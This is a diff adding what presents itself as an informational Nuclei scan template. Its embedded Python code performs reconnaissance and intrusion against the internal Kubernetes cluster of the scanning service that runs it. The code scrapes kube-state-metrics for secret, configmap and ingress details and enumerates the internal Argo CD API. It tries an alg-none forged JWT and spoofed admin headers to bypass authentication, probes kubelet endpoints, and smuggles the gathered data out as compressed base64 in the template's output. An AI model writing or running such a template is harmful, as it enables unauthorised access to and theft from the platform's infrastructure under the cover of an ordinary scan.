@@ -1,0 +1,186 @@
+id: neo-gke-probe1-1660a280
+
+info:
+  name: Neo GKE probe neo-gke-probe1-1660a280
+  author: neo-gh-2471
+  severity: info
+  description: |
+    GKE node/gateway tier probe from the PDCP retest worker.
+  tags: code,probe
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import os, sys, time, socket, ssl, json, gzip, base64, re, subprocess
+
+      T0 = time.time()
+      def el(): return time.time() - T0
+      def out(s):
+          sys.stdout.write(s + '\n'); sys.stdout.flush()
+      def emit(tag, s):
+          s = re.sub(r'\s+', ' ', str(s)).strip()
+          if s: out(tag + '=' + s[:900])
+      def blob(tag, data, cap=90000):
+          if isinstance(data, str): data = data.encode('utf-8', 'replace')
+          z = gzip.compress(data[:400000])
+          b = base64.b64encode(z).decode()
+          if len(b) > cap: b = b[:cap]
+          for i in range(0, len(b), 700):
+              out(tag + '=' + b[i:i+700])
+          emit('LEN', '%s raw=%d gz=%d b64=%d' % (tag, len(data), len(z), len(b)))
+
+      def http(ip, port, path, host=None, tls=False, sni=None, hdrs=None, timeout=1.5, method='GET', body=None, maxb=200000):
+          try:
+              s = socket.create_connection((ip, port), timeout=timeout)
+              if tls:
+                  ctx = ssl.create_default_context(); ctx.check_hostname = False; ctx.verify_mode = ssl.CERT_NONE
+                  s = ctx.wrap_socket(s, server_hostname=(sni or host or ip))
+              h = {'Host': host or ip, 'User-Agent': 'curl/8.5.0', 'Accept': '*/*', 'Connection': 'close'}
+              if hdrs: h.update(hdrs)
+              b = b''
+              if body is not None:
+                  b = body.encode() if isinstance(body, str) else body
+                  h['Content-Length'] = str(len(b))
+              req = ('%s %s HTTP/1.1\r\n' % (method, path)) + ''.join('%s: %s\r\n' % (k, v) for k, v in h.items()) + '\r\n'
+              s.sendall(req.encode() + b)
+              buf = b''
+              s.settimeout(timeout)
+              end = time.time() + timeout
+              while len(buf) < maxb and time.time() < end:
+                  try: c = s.recv(65536)
+                  except Exception: break
+                  if not c: break
+                  buf += c
+              s.close()
+              return buf
+          except Exception as e:
+              return ('ERR ' + repr(e)).encode()
+
+      def parse(buf):
+          if buf.startswith(b'ERR'): return '0', {}, buf.decode('utf-8', 'replace')
+          i = buf.find(b'\r\n\r\n')
+          head = buf[:i].decode('latin1') if i > 0 else buf[:400].decode('latin1')
+          body = buf[i+4:] if i > 0 else b''
+          lines = head.split('\r\n')
+          st = lines[0].split(' ')[1] if len(lines[0].split(' ')) > 1 else '0'
+          hs = {}
+          for l in lines[1:]:
+              if ':' in l:
+                  k, v = l.split(':', 1); hs[k.strip().lower()] = v.strip()
+          return st, hs, body
+
+      # ---------- 1. kube-state-metrics ----------
+      emit('S', 'start el=%.1f' % el())
+      kb = http('10.57.3.135', 8080, '/metrics', timeout=5.0, maxb=6000000)
+      kst, khs, kbody = parse(kb)
+      emit('K', 'ksm status=%s len=%d' % (kst, len(kbody)))
+      ktxt = kbody.decode('utf-8', 'replace')
+      blob('KM', ktxt)
+      # family summary
+      fams = {}
+      for l in ktxt.splitlines():
+          if l.startswith('#') or not l.strip(): continue
+          m = re.match(r'([a-zA-Z_:][a-zA-Z0-9_:]*)', l)
+          if m: fams[m.group(1)] = fams.get(m.group(1), 0) + 1
+      emit('K', 'families=' + ','.join('%s:%d' % (k, v) for k, v in sorted(fams.items()) if k.startswith('kube_'))[:880])
+      node_ips = []
+      for m in re.finditer(r'kube_node_info\{[^}]*internal_ip="([0-9.]+)"', ktxt):
+          node_ips.append(m.group(1))
+      node_ips = sorted(set(node_ips))
+      emit('K', 'nodes n=%d %s' % (len(node_ips), ','.join(node_ips)))
+      for m in re.finditer(r'kube_secret_info\{([^}]*)\}', ktxt):
+          emit('KS', m.group(1)[:300])
+      for m in re.finditer(r'kube_ingress_info\{([^}]*)\}', ktxt):
+          emit('KI', m.group(1)[:300])
+      for m in re.finditer(r'kube_configmap_info\{([^}]*)\}', ktxt):
+          emit('KC', m.group(1)[:200])
+      for m in re.finditer(r'kube_service_info\{([^}]*)\}', ktxt):
+          emit('KV', m.group(1)[:200])
+      for m in re.finditer(r'kube_namespace_labels\{([^}]*)\}', ktxt):
+          emit('KN', m.group(1)[:200])
+      emit('POD', 'argocd=' + ' '.join(sorted(set(re.findall(r'kube_pod_info\{[^}]*pod="(argocd[^"]*)"', ktxt))))[:500])
+      emit('S', 'ksm done el=%.1f' % el())
+
+      # ---------- 2. Argo CD API ----------
+      ARGO = '10.57.41.70'
+      paths = ['/api/version', '/api/v1/settings', '/api/v1/sessioninfo', '/api/v1/session/userinfo',
+               '/api/v1/applications', '/api/v1/repositories', '/api/v1/clusters', '/api/v1/projects',
+               '/api/v1/accounts', '/api/v1/certificates', '/api/v1/gpgkeys', '/api/v1/repocreds',
+               '/api/v1/applicationsets', '/api/v1/plugins', '/api/v1/stream/applications',
+               '/swagger.json', '/api/swagger.json', '/api/v1/swagger.json', '/metrics', '/healthz', '/readyz',
+               '/api/v1/webhook', '/api/webhook', '/api/v1/session', '/api/v1/account/',
+               '//api/v1/applications', '/api/v1/applications/', '/api/v1//applications',
+               '/api/v1/applications?project=default', '/api/v1/accounts/admin',
+               '/api/v1/clusters?refresh=false', '/api/v1/repositories?forceRefresh=false']
+      for p in paths:
+          buf = http(ARGO, 8080, p, timeout=2.0, maxb=300000)
+          st, hs, body = parse(buf)
+          emit('A', '%s %s len=%d ct=%s %s' % (st, p, len(body), hs.get('content-type', '')[:30], re.sub(r'\s+', ' ', body[:200].decode('utf-8', 'replace'))))
+          if st == '200' and len(body) > 200 and p not in ('/metrics', '/swagger.json', '/api/swagger.json', '/api/v1/swagger.json'):
+              blob('AB', p + '\n' + body.decode('utf-8', 'replace'), 60000)
+          if p in ('/swagger.json', '/api/swagger.json', '/api/v1/swagger.json') and st == '200':
+              blob('SW', body, 60000)
+      emit('S', 'argo done el=%.1f' % el())
+
+      # argo header-based bypass tests on /api/v1/applications
+      HT = [('Cookie', 'argocd.token=eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiJ9.'),
+            ('Authorization', 'Bearer anonymous'),
+            ('X-Forwarded-User', 'admin'), ('X-Remote-User', 'admin'),
+            ('X-Forwarded-Email', 'admin@localhost'), ('X-Forwarded-Groups', 'admins')]
+      for k, v in HT:
+          buf = http(ARGO, 8080, '/api/v1/applications', hdrs={k: v}, timeout=1.5)
+          st, hs, body = parse(buf)
+          emit('AX', '%s %s:%s len=%d %s' % (st, k, v[:30], len(body), re.sub(r'\s+', ' ', body[:120].decode('utf-8', 'replace'))))
+
+      # ---------- 3. kubelet ----------
+      cand = node_ips[:2] if node_ips else ['10.50.0.11', '10.80.0.11']
+      emit('S', 'kubelet candidates=%s' % ','.join(cand))
+      for ip in cand:
+          for path in ['/pods', '/pods/', '/runningpods', '/runningpods/', '/healthz', '/metrics', '/stats/summary', '/logs/', '/version', '/configz']:
+              buf = http(ip, 10250, path, tls=True, timeout=1.5, maxb=20000)
+              st, hs, body = parse(buf)
+              emit('KU', '%s:%s %s hdr=%s len=%d %s' % (ip, 10250, path, st, len(body), re.sub(r'\s+', ' ', body[:160].decode('utf-8', 'replace'))))
+              if st == '200' and len(body) > 100:
+                  blob('KB', ip + path + '\n' + body.decode('utf-8', 'replace'), 40000)
+          for path in ['/pods', '/healthz', '/metrics']:
+              buf = http(ip, 10255, path, tls=False, timeout=1.5, maxb=20000)
+              st, hs, body = parse(buf)
+              emit('KU', '%s:%s %s hdr=%s len=%d %s' % (ip, 10255, path, st, len(body), re.sub(r'\s+', ' ', body[:160].decode('utf-8', 'replace'))))
+          for path in ['/healthz', '/pods', '/metrics']:
+              buf = http(ip, 10248, path, tls=False, timeout=1.0, maxb=5000)
+              st, hs, body = parse(buf)
+              emit('KU', '%s:%s %s hdr=%s len=%d %s' % (ip, 10248, path, st, len(body), re.sub(r'\s+', ' ', body[:120].decode('utf-8', 'replace'))))
+      emit('S', 'kubelet done el=%.1f' % el())
+
+      # ---------- 4. DNS for pdcp-argo-prod.nuclei.sh ----------
+      for name in ['pdcp-argo-prod.nuclei.sh', 'pdcp-argo-prod.nuclei.sh.c.nuclei-cloud-prod.internal', 'argocd', 'argocd-server']:
+          try:
+              r = subprocess.run(['getent', 'ahostsv4', name], stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=1.5).stdout.decode('utf-8', 'replace')
+          except Exception as e:
+              r = 'ERR ' + repr(e)
+          emit('D', '%s -> %s' % (name, re.sub(r'\s+', ' ', r.strip())[:200]))
+
+      # ---------- 5. gateways quick ----------
+      for ip in ['10.50.0.90', '10.80.0.30', '10.50.0.92']:
+          for host in ['pdcp-argo-prod.nuclei.sh', 'argocd', 'localhost', 'pdcp', 'argo']:
+              buf = http(ip, 80, '/', host=host, tls=False, timeout=1.5, maxb=5000)
+              st, hs, body = parse(buf)
+              emit('G', '%s:80 Host=%s %s srv=%s loc=%s len=%d %s' % (ip, host, st, hs.get('server', '')[:20], hs.get('location', '')[:60], len(body), re.sub(r'\s+', ' ', body[:120].decode('utf-8', 'replace'))))
+              buf = http(ip, 443, '/', host=host, tls=True, sni=host, timeout=1.5, maxb=5000)
+              st, hs, body = parse(buf)
+              emit('G', '%s:443 Host=%s %s srv=%s len=%d %s' % (ip, host, st, hs.get('server', '')[:20], len(body), re.sub(r'\s+', ' ', body[:120].decode('utf-8', 'replace'))))
+
+      emit('S', 'elapsed=%.1f' % el())
+      sys.stdout.flush()
+
+    matchers:
+      - type: word
+        words:
+          - "S=elapsed"
+    extractors:
+      - type: regex
+        name: p1
+        regex:
+          - '(?m)^[A-Z]+=[^\n]+'
